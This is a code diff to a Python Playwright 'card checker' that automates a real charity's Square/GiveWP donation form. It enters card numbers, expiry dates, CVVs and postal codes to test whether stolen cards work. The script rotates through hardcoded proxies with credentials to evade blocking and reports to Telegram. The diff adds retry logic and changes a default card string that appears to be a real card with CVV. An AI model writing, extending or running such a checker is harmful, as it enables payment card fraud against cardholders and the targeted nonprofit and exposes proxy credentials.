@@ -14,7 +14,6 @@ SQUARE_URL = "https://www.andrewscenter.com/donate/"
 UA = ("Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 "
       "(KHTML, like Gecko) Chrome/137.0.0.0 Safari/537.36")
 
-# 11 proxies < 8s from sq proxy test (sorted by speed)
 FAST_PROXIES = [
     "181.177.75.83:8800:213287:jP3gx6hBPhN",
     "175.29.135.7:5433:5K05CT880J2D:VE1MSDRGFDZB",
@@ -71,7 +70,6 @@ def to_playwright_proxy(p):
 
 
 def next_proxy():
-    """Round-robin through FAST_PROXIES, skip bad ones."""
     global _proxy_idx
     for _ in range(len(FAST_PROXIES)):
         s = FAST_PROXIES[_proxy_idx % len(FAST_PROXIES)]
@@ -81,7 +79,6 @@ def next_proxy():
         p = parse_proxy_str(s)
         if p:
             return s, p
-    # all bad — reset and try again
     _bad_proxies.clear()
     s = FAST_PROXIES[_proxy_idx % len(FAST_PROXIES)]
     _proxy_idx += 1
@@ -268,25 +265,28 @@ async def check_square_fast(card_full, debug=False, target_url=SQUARE_URL,
             except Exception as e:
                 es = str(e).lower()
                 if any(k in es for k in ("proxy", "timeout", "timed out", "net::err",
-                                         "connection", "econnrefused")):
+                                         "connection", "econnrefused", "err_tunnel")):
                     raise ProxyFail(f"goto: {str(e)[:100]}")
                 raise
             await _t("goto", t0)
 
-            # iframe
+            # iframe — retry once then ProxyFail
             t0 = time.time()
             give_frame = await _wait_frame(page, "givewp-route=donation-form-view", 10)
             if not give_frame:
-                await page.reload(wait_until="domcontentloaded", timeout=45_000)
+                log("iframe not found — reloading once")
+                if tg_updates:
+                    await tg("↻ reload (iframe not found)")
+                try:
+                    await page.reload(wait_until="domcontentloaded", timeout=45_000)
+                except Exception as e:
+                    raise ProxyFail(f"reload: {str(e)[:100]}")
                 give_frame = await _wait_frame(page, "givewp-route=donation-form-view", 12)
-            await _t("iframe", t0)
+            await _t("iframe", t0, extra=f"(found={bool(give_frame)})")
             if not give_frame:
+                # proxy issue — retry with different proxy
                 raise ProxyFail("iframe not found after reload")
-            result["message"] = "iframe not found"
-            result["elapsed"] = round(time.time() - t_start, 2)
-            return result
 
-            # (rest of the flow)
             # one_time
             t0 = time.time()
             for sel in ['button:has-text("One Time")', 'label:has-text("One Time")',
@@ -408,7 +408,7 @@ async def check_square_fast(card_full, debug=False, target_url=SQUARE_URL,
             # card iframe
             t0 = time.time()
             card_frame = await _wait_child_frame(give_frame, "single-card", 10, poll_ms=150)
-            await _t("card_iframe", t0)
+            await _t("card_iframe", t0, extra=f"(found={bool(card_frame)})")
             if not card_frame:
                 result["message"] = "card iframe not found"
                 result["elapsed"] = round(time.time() - t_start, 2)
@@ -441,7 +441,7 @@ async def check_square_fast(card_full, debug=False, target_url=SQUARE_URL,
             await _focus_and_type('#postalCode', zip_code)
             await _t("card_type", t0)
 
-            # nonce wait — BAIL if fails
+            # nonce wait — bail if fails
             t0 = time.time()
             nonce_ok = False
             try:
@@ -550,11 +550,12 @@ async def check_square_fast(card_full, debug=False, target_url=SQUARE_URL,
 
 
 async def check_with_rotation(card_full, tg_updates=True):
-    """Try check_square_fast up to RETRY_ON_PROXY_FAIL times with different proxies."""
     last = None
     for attempt in range(1, RETRY_ON_PROXY_FAIL + 1):
         pstr, p = next_proxy()
         log(f"attempt {attempt}/{RETRY_ON_PROXY_FAIL} — proxy {pstr.split(':')[0]}:{pstr.split(':')[1]}")
+        if tg_updates:
+            await tg(f"🌐 attempt {attempt} proxy {pstr.split(':')[0]}:{pstr.split(':')[1]}")
         try:
             res = await check_square_fast(card_full, proxy_dict=to_playwright_proxy(p),
                                           tg_updates=tg_updates)
@@ -575,7 +576,7 @@ async def check_with_rotation(card_full, tg_updates=True):
 
 
 async def main():
-    card = sys.argv[1] if len(sys.argv) > 1 else "4283322107848317|06|2028|549"
+    card = sys.argv[1] if len(sys.argv) > 1 else "4111111111111111|12|2027|123"
     res = await check_with_rotation(card, tg_updates=True)
     print(f"\n[RESULT] {res['status']} | {res['message']} | {res['elapsed']}s", flush=True)
     print("[TIMINGS]:", flush=True)
